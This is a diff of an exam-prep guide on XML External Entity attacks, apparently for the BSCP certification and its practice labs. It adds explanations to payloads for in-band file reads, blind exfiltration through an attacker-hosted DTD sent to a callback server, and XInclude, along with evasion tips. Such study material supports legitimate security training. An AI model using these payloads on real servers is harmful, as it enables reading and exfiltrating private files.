@@ -1,10 +1,10 @@
 # XML External Entity (XXE)
 
-[← Back to index](../README.md) · Stage 3 (read the file)
+[← Back to index](../README.md) · Stage 3 (read the secret) · Read the [mindset page](../methodology/mindset.md) first.
 
-If a feature parses XML with external entities enabled, you can declare an entity that reads a local file.
+**Why it exists:** XML lets a document define *entities* — named placeholders — and an "external" entity can point at a URL or a **local file**, which the parser dutifully fetches and inlines. If the app parses your XML with external entities enabled (the default in many old parsers), you declare an entity pointing at `/home/carlos/secret` and the parser reads it for you. On BSCP it's a Stage-3 route wherever a feature accepts XML.
 
-> **The one rule:** Reflected → direct entity read. Not reflected → blind via an external DTD to Collaborator. Can't control the DOCTYPE → XInclude.
+> **The one rule:** reflected → direct entity read; not reflected → blind via an external DTD to Collaborator; can't control the DOCTYPE → XInclude.
 
 ## Decision tree
 
@@ -13,7 +13,7 @@ flowchart TD
   A["Feature parses XML?"] --> B{"Can you add a DOCTYPE?"}
   B -->|no| XI["XInclude attack"]
   B -->|yes| C{"Is a parsed value reflected?"}
-  C -->|yes| IN["In-band: entity -> file in response"]
+  C -->|yes| IN["In-band: entity -> file in the response"]
   C -->|no| D{"Any error output?"}
   D -->|yes| ERR["Error-based exfil"]
   D -->|no| OOB["Blind: external DTD -> Collaborator"]
@@ -23,20 +23,23 @@ flowchart TD
   XI --> OUT
 ```
 
-## 1. Find XML input
+## 1. Find XML input — including hidden XML
 
-SOAP, stock-check, file import, SAML, or a JSON endpoint that also accepts XML if you change `Content-Type` to `application/xml`. Office/SVG uploads are XML too.
+The obvious cases are SOAP, a stock-check, a file import. The non-obvious one worth trying: a **JSON endpoint that also accepts XML** if you change `Content-Type: application/xml` and send an XML body — many frameworks parse both. Office docs and SVG uploads are XML too.
 
-## 2. In-band file read
+## 2. In-band read — why it works
 
+You define an external entity pointing at the file, then reference it where a value gets **echoed back** in the response — the parser substitutes the file's contents before rendering:
 ```xml
 <?xml version="1.0"?>
 <!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///home/carlos/secret"> ]>
 <stockCheck><productId>&xxe;</productId></stockCheck>
+<!-- the reflected productId now contains the file -->
 ```
 
-## 3. Blind / out-of-band
+## 3. Blind / out-of-band — why an external DTD
 
+**Why:** if nothing is reflected, you can't *see* the entity's value — so you make the parser **send it to you**. You host a malicious DTD on your exploit server; the target fetches it, and a parameter entity inside exfils the file to Collaborator:
 ```xml
 <!-- malicious.dtd on your exploit server -->
 <!ENTITY % file SYSTEM "file:///home/carlos/secret">
@@ -46,22 +49,23 @@ SOAP, stock-check, file import, SAML, or a JSON endpoint that also accepts XML i
 ```xml
 <!-- trigger request -->
 <!DOCTYPE foo [ <!ENTITY % xxe SYSTEM "https://EXPLOIT/malicious.dtd"> %xxe; ]>
-<stockCheck><productId>1</productId></stockCheck>
-<!-- file arrives in Collaborator. Use ftp:// or a PHP base64 filter if newlines break the URL. -->
+...
+<!-- the file arrives in Collaborator; use ftp:// or a PHP base64 filter if newlines break the URL -->
 ```
 
-## 4. Can't control the DOCTYPE? XInclude
+## 4. Can't add a DOCTYPE? XInclude — why
 
+**Why:** if your input is only a *value* inside a server-built XML document, you can't declare a DOCTYPE — but XInclude pulls in a file without needing one:
 ```xml
 <foo xmlns:xi="http://www.w3.org/2001/XInclude">
  <xi:include parse="text" href="file:///home/carlos/secret"/>
 </foo>
 ```
 
-## Troubleshooting
+## Failure modes
 
-- **Entity not expanded** → external entities off for inline DTDs; use the out-of-band external-DTD method.
-- **File has newlines / special chars** → breaks a URL; exfil via `ftp://` or a PHP base64 filter.
+- **Entity not expanded** → external entities are off for *inline* DTDs; switch to the out-of-band external-DTD method.
+- **File has newlines/special chars** → they break the exfil URL; use `ftp://` or a PHP base64 filter wrapper.
 - **No DOCTYPE allowed** → XInclude.
-- **JSON endpoint** → change `Content-Type` to `application/xml`.
-- **Blind with errors** → error-based DTD to leak the file in an error.
+- **JSON-only endpoint** → change `Content-Type` to `application/xml` and send XML anyway.
+- **Blind but errors show** → use the error-based DTD to leak the file inside an error message.
